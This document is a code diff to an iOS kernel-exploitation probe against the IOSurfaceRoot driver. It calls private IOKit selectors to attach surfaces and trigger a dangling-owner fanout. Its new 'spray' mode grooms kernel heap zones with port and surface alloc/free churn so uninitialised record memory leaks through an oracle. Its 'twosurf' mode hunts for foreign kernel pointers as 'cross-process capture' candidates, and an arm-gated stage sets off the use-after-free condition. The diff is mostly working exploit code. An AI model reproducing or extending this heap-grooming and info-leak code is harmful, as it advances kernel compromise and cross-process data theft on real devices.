@@ -81,8 +81,13 @@ typedef void (*p199_rel_t)(CFTypeRef);
    nothing ever incremented the use count. */
 typedef void (*p199_ucv_t)(CFTypeRef);
 typedef int  (*p199_ucg_t)(CFTypeRef);
+/* v10: our own surface's userland mapping — the cross-process discriminator
+   (the PiP observation): the client-info VAs compared against the base
+   THE KERNEL MAPPED FOR US. OWN => self-record, layout churn. A qword that
+   matches neither base / repeats across attaches => foreign or global. */
+typedef void *(*p199_base_t)(CFTypeRef);
 
-#define P199_BUILD      @"p199-dangling-owner-v9-purgearm"
+#define P199_BUILD      @"p199-dangling-owner-v10-spraydisc"
 #define P199_N_DANGLE   8
 #define P199_CHURN      64
 
@@ -98,6 +103,7 @@ static p199_rel_t     sRel;
 static p199_ucv_t     sInc, sDec;
 static p199_ucg_t     sGetUse;
 static p199_method_t  sMethod;
+static p199_base_t    sGetBase;
 
 static const char *p199_root = "IOSurfaceRoot";
 typedef struct { uint64_t a, b, c; } p199_in24_t;
@@ -181,8 +187,7 @@ static BOOL p199_drain(mach_port_t wp, p199_msg_t *out) {
     }
     return YES;
 }
-static CFTypeRef p199_mk_surf(void) {
-    int32_t w = 64, h = 64;
+static CFTypeRef p199_mk_surf_wh(int32_t w, int32_t h) {
     CFMutableDictionaryRef p = CFDictionaryCreateMutable(
         kCFAllocatorDefault, 2, &kCFTypeDictionaryKeyCallBacks,
         &kCFTypeDictionaryValueCallBacks);
@@ -195,6 +200,7 @@ static CFTypeRef p199_mk_surf(void) {
     CFRelease(p);
     return s;
 }
+static CFTypeRef p199_mk_surf(void) { return p199_mk_surf_wh(64, 64); }
 
 @implementation P199DanglingOwner
 
@@ -210,7 +216,8 @@ static CFTypeRef p199_mk_surf(void) {
        LabLocalMilitaryNow() ?: @"?", P199_BUILD]);
     O([NSString stringWithFormat:@"machine %@  os %@", [LabDeviceProfile machine] ?: @"?",
        [LabDeviceProfile osversion] ?: @"?"]);
-    O(@"DANGLING-OWNER PROBE v5: A=clean fanout receipt via the RE-proven recipe — sel-4 ATTACH {sid} "
+    O(@"DANGLING-OWNER PROBE v10 (Documents/p199_mode.txt = spray|twosurf|solo1|solo0; default = the "
+      @"v9 recipe): A=clean fanout receipt via the RE-proven recipe — sel-4 ATTACH {sid} "
       @"(populates our connection's clients[] — the notifyOne validation), sel-17 async register, "
       @"sel-15 DECREMENT {sid,0} (the only fanout call site in the kext), wake-port drain + message-body "
       @"band scan (the uninit-record-words oracle). B (ARM-GATED p199_arm.txt)=register 8 nodes then "
@@ -228,6 +235,20 @@ static CFTypeRef p199_mk_surf(void) {
     BOOL arm = [fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p199_arm.txt"]];
     O([NSString stringWithFormat:@"[arm] %@ (stage B will %@)", arm ? @"ARMED" : @"SAFE",
        arm ? @"register + SIGKILL self" : @"clean stage A only"]);
+    /* v10 mode selection: Documents/p199_mode.txt picks the stage-A variant
+       per tap WITHOUT rebuilds (the arm-file law pattern).
+         "spray"   = pre-dirty the record zone, then the v9 recipe (the
+                     band=0 x16 DETERMINISM means the oracle needs recycle).
+         "twosurf" = attach TWO surfaces and compare each client-info
+                     against that surface's KNOWN mapped base — the
+                     cross-process discriminator for the PiP observation.
+         "solo1"/"solo0" = transition-attribution (one direction only). */
+    NSString *mode = [NSString stringWithContentsOfFile:
+                        [docs stringByAppendingPathComponent:@"p199_mode.txt"]
+                    encoding:NSUTF8StringEncoding error:nil] ?: @"";
+    mode = [mode stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceAndNewlineCharacterSet]];
+    O([NSString stringWithFormat:@"[mode] %@ (spray|twosurf|solo1|solo0; default = the v9 recipe)",
+       mode.length ? mode : @"(none — v9 recipe)"]);
 
     void *iokit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY);
     sMatch  = (p199_match_t)dlsym(iokit, "IOServiceMatching");
@@ -243,11 +264,12 @@ static CFTypeRef p199_mk_surf(void) {
     sDec    = (p199_ucv_t)dlsym(RTLD_DEFAULT, "IOSurfaceDecrementUseCount");
     sGetUse = (p199_ucg_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetUseCount");
     sMethod = (p199_method_t)dlsym(iokit, "IOConnectCallMethod");
+    sGetBase = (p199_base_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetBaseAddress");
     O([NSString stringWithFormat:@"dlsym: match=%d svc=%d open=%d close=%d async=%d create=%d getid=%d "
-                                @"usecount(inc=%d dec=%d get=%d) method=%d",
+                                @"usecount(inc=%d dec=%d get=%d) method=%d base=%d",
         sMatch != NULL, sGetSvc != NULL, sOpen != NULL, sClose != NULL, sACall != NULL,
         sCreate != NULL, sGetID != NULL, sInc != NULL, sDec != NULL, sGetUse != NULL,
-        sMethod != NULL]);
+        sMethod != NULL, sGetBase != NULL]);
     if (!sMatch || !sGetSvc || !sOpen || !sACall || !sCreate || !sGetID || !sRel) {
         O(@"STOP: symbol resolution failed");
         if (lfd >= 0) close(lfd);
@@ -308,6 +330,9 @@ static CFTypeRef p199_mk_surf(void) {
     CFTypeRef s = p199_mk_surf();
     uint32_t sid = s ? sGetID(s) : 0;
     O([NSString stringWithFormat:@"[surf] %@ sid=%u", s ? @"ok" : @"fail", sid]);
+    void *ownBase = (s && sGetBase) ? sGetBase(s) : NULL;
+    if (s) O([NSString stringWithFormat:@"[own-VA] our surface's mapped backing base: %p — the client-info "
+                                    @"VAs are compared against this (OWN vs FOREIGN)", ownBase]);
     /* v7: ISOLATION + THE REORDERED RECIPE. The v6 tap decoded: sel-4 attach
        SUCCEEDS with the full 0xc68 out struct (client-info carries the
        recorded userland VA + surface geometry — the attach is PROVEN), but
@@ -367,8 +392,74 @@ static CFTypeRef p199_mk_surf(void) {
         for (size_t i = 0; i < cinfoN && i < 0x40; i++) [hex appendFormat:@"%02x", cinfo[i]];
         O([NSString stringWithFormat:@"[A4] ATTACHED (client-info %zu bytes, first 0x40: %@)", cinfoN,
            hex.length ? hex : @"(none)"]);
+        /* v10: the client-info decode — [q0][q1][q2][q3=sid][geom tail].
+           Verdicts vs OUR mapped base (the PiP question): OWN(BASE) |
+           OWN(NEAR) | FOREIGN-CAND. The q1/q2 separation is the observed
+           A/B signal (80KB solo vs 1.29MB with PiP = the plane-pair
+           signature). */
+        if (cinfoN >= 0x20) {
+            uint64_t q0, q1, q2, q3;
+            memcpy(&q0, cinfo, 8);
+            memcpy(&q1, cinfo + 8, 8);
+            memcpy(&q2, cinfo + 16, 8);
+            memcpy(&q3, cinfo + 24, 8);
+            uint64_t b0 = (uint64_t)(uintptr_t)ownBase;
+            uint64_t d0 = (q0 > b0) ? (q0 - b0) : (b0 - q0);
+            const char *v0 = !b0 ? "N/A(no-own-base)"
+                             : (q0 == b0) ? "OWN(BASE)"
+                             : (d0 < 0x200000) ? "OWN(NEAR)" : "FOREIGN-CAND";
+            O([NSString stringWithFormat:@"[clientinfo] q0=%#llx (%@) q1=%#llx q2=%#llx (q1/q2 separation "
+                                        @"=%lld bytes) q3=%llu (sid) — the PiP A/B question: this tap's "
+                                        @"state is '%@'; run the same mode with PiP ON to compare",
+               (unsigned long long)q0, [NSString stringWithUTF8String:v0],
+               (unsigned long long)q1, (unsigned long long)q2,
+               (long long)(q1 > q2 ? (long long)(q1 - q2) : -(long long)(q2 - q1)),
+               (unsigned long long)q3,
+               [mode isEqualToString:@"twosurf"] ? @"twosurf" : (mode.length ? mode : @"default")]);
+        }
     } else {
         O(@"[A4] attach refused — decode: already-attached or root-lookup (the shared err+5 path)");
+    }
+    /* v10 twosurf: the CROSS-PROCESS DISCRIMINATOR (the PiP observation).
+       Attach a SECOND surface and compare each client-info against that
+       surface's OWN mapped base: q0==own-BASE => the kernel records OUR
+       mapping (self-record; PiP merely churns the layout). A qword that is
+       IDENTICAL across both attaches, or matches NEITHER base => a global/
+       foreign pointer in the record = the cross-process capture candidate
+       (the p198-class question). */
+    if ([mode isEqualToString:@"twosurf"] && s && sCreate && sRel && sGetBase && sMethod && kr4 == KERN_SUCCESS) {
+        CFTypeRef s2 = p199_mk_surf_wh(192, 192);
+        if (s2) {
+            uint32_t sid2 = sGetID(s2);
+            void *base2 = sGetBase(s2);
+            O([NSString stringWithFormat:@"[twosurf] B sid=%u own-base=%p", sid2, base2]);
+            uint64_t cin2[1] = { sid2 };
+            uint8_t cinfo2[0xc68];
+            memset(cinfo2, 0, sizeof cinfo2);
+            size_t n2 = sizeof cinfo2;
+            uint32_t o2 = 0;
+            kern_return_t k42 = sMethod(conn, 4, cin2, 1, NULL, 0, NULL, &o2, cinfo2, &n2);
+            O([NSString stringWithFormat:@"[twosurf] sel-4 attach {sid=%u} -> kr=%#x (%zu bytes)",
+               sid2, (unsigned)k42, n2]);
+            if (k42 == KERN_SUCCESS && n2 >= 0x20) {
+                uint64_t qA[4], qB[4];
+                memcpy(qA, cinfo, 32);
+                memcpy(qB, cinfo2, 32);
+                for (int i = 0; i < 3; i++) {
+                    const char *ver;
+                    if (qA[i] == qB[i]) ver = "A==B — GLOBAL/foreign candidate";
+                    else if (ownBase && qA[i] == (uint64_t)(uintptr_t)ownBase) ver = "A=own-base(A)";
+                    else if (base2 && qB[i] == (uint64_t)(uintptr_t)base2) ver = "B=own-base(B)";
+                    else ver = "per-attach VAs (differs)";
+                    O([NSString stringWithFormat:@"[twosurf] q%d: A=%#llx B=%#llx — %@",
+                       i, (unsigned long long)qA[i], (unsigned long long)qB[i],
+                       [NSString stringWithUTF8String:ver]]);
+                }
+                O(@"[twosurf] verdict: any A==B equality = GLOBAL/foreign capture candidate; "
+                  @"q0=each-own-base = SELF-record (PiP churns layout only). Run piP ON for the A/B.");
+            }
+            sRel(s2);
+        }
     }
     stats13("post-attach");
     /* A5: register AFTER the attach — the v6 failing case, isolated */
@@ -399,21 +490,59 @@ static CFTypeRef p199_mk_surf(void) {
         kern_return_t k14b = sMethod ? sMethod(conn, 14, s14b, 2, NULL, 0, NULL, &s14N, NULL, NULL)
                                      : (kern_return_t)0xe00002c7;
         O([NSString stringWithFormat:@"[A] sel-14 {sid=%u, 1} (purgeable arm B) -> kr=%#x", sid, (unsigned)k14b]);
+        /* v10 spray-mode: dirty the record zone RIGHT before the trigger.
+           16/16 v9 receipts came back band=0 (fresh-page determinism) —
+           the uninit-words oracle needs the fanout record allocation to
+           RECYCLE dirty memory: free-then-realloc churn of similar-size
+           kernel allocations (ports + surfaces), no attach/dec churn. */
+        if ([mode isEqualToString:@"spray"] && sCreate && sRel) {
+            O(@"[SPRAY] pre-dirtying the record zone: 16 port alloc/free + 12 surface create/release "
+              @"(sizes 64/128/256), then the trigger — band>0 = THE ORACLE DELIVERED");
+            for (int i = 0; i < 16; i++) {
+                mach_port_t p2 = MACH_PORT_NULL;
+                if (mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &p2) == KERN_SUCCESS)
+                    mach_port_mod_refs(mach_task_self(), p2, MACH_PORT_RIGHT_RECEIVE, -1);
+            }
+            static const int szc[3] = { 64, 128, 256 };
+            for (int i = 0; i < 12; i++) {
+                CFTypeRef sw = p199_mk_surf_wh(szc[i % 3], szc[i % 3]);
+                if (sw) sRel(sw);
+            }
+        }
         p199_msg_t m = {0};
         int got = 0;
-        for (int round = 0; round < 4 && !got; round++) {
-            uint64_t dec0[2] = { sid, 0 };
-            uint32_t dN = 0;
-            kern_return_t r0 = sMethod ? sMethod(conn, 15, dec0, 2, NULL, 0, NULL, &dN, NULL, NULL)
-                                       : (kern_return_t)0xe00002c7;
-            O([NSString stringWithFormat:@"[A] sel-15 {sid=%u, 0} round %d -> kr=%#x", sid, round, (unsigned)r0]);
-            for (int i = 0; i < 2 && !got; i++) got = p199_drain(wp, &m);
-            if (got) break;
-            uint64_t dec1[2] = { sid, 1 };
-            kern_return_t r1 = sMethod ? sMethod(conn, 15, dec1, 2, NULL, 0, NULL, &dN, NULL, NULL)
-                                       : (kern_return_t)0xe00002c7;
-            O([NSString stringWithFormat:@"[A] sel-15 {sid=%u, 1} round %d -> kr=%#x", sid, round, (unsigned)r1]);
-            for (int i = 0; i < 2 && !got; i++) got = p199_drain(wp, &m);
+        if ([mode isEqualToString:@"solo1"] || [mode isEqualToString:@"solo0"]) {
+            /* v10 attribution: ONE direction only. Receipt in solo1 => the
+               UPPER half ({sid,1}) is the trigger (the dual-half CAS law),
+               PROVEN; receipt in solo0 => the lower half. No receipt =>
+               the OTHER direction carries the transition (or arms matter). */
+            int d = [mode isEqualToString:@"solo1"] ? 1 : 0;
+            O([NSString stringWithFormat:@"[SOLO] direction=%d only — a receipt here attributes the "
+                                    @"1->0 transition (16 taps can't: both directions ran before each)", d]);
+            for (int round = 0; round < 6 && !got; round++) {
+                uint64_t decx[2] = { sid, (uint64_t)d };
+                uint32_t dN = 0;
+                kern_return_t rx = sMethod ? sMethod(conn, 15, decx, 2, NULL, 0, NULL, &dN, NULL, NULL)
+                                           : (kern_return_t)0xe00002c7;
+                O([NSString stringWithFormat:@"[A] sel-15 {sid=%u, %d} round %d -> kr=%#x",
+                   sid, d, round, (unsigned)rx]);
+                for (int i = 0; i < 2 && !got; i++) got = p199_drain(wp, &m);
+            }
+        } else {
+            for (int round = 0; round < 4 && !got; round++) {
+                uint64_t dec0[2] = { sid, 0 };
+                uint32_t dN = 0;
+                kern_return_t r0 = sMethod ? sMethod(conn, 15, dec0, 2, NULL, 0, NULL, &dN, NULL, NULL)
+                                           : (kern_return_t)0xe00002c7;
+                O([NSString stringWithFormat:@"[A] sel-15 {sid=%u, 0} round %d -> kr=%#x", sid, round, (unsigned)r0]);
+                for (int i = 0; i < 2 && !got; i++) got = p199_drain(wp, &m);
+                if (got) break;
+                uint64_t dec1[2] = { sid, 1 };
+                kern_return_t r1 = sMethod ? sMethod(conn, 15, dec1, 2, NULL, 0, NULL, &dN, NULL, NULL)
+                                           : (kern_return_t)0xe00002c7;
+                O([NSString stringWithFormat:@"[A] sel-15 {sid=%u, 1} round %d -> kr=%#x", sid, round, (unsigned)r1]);
+                for (int i = 0; i < 2 && !got; i++) got = p199_drain(wp, &m);
+            }
         }
         for (int i = 0; i < 10 && !got; i++) got = p199_drain(wp, &m);
         if (got) {
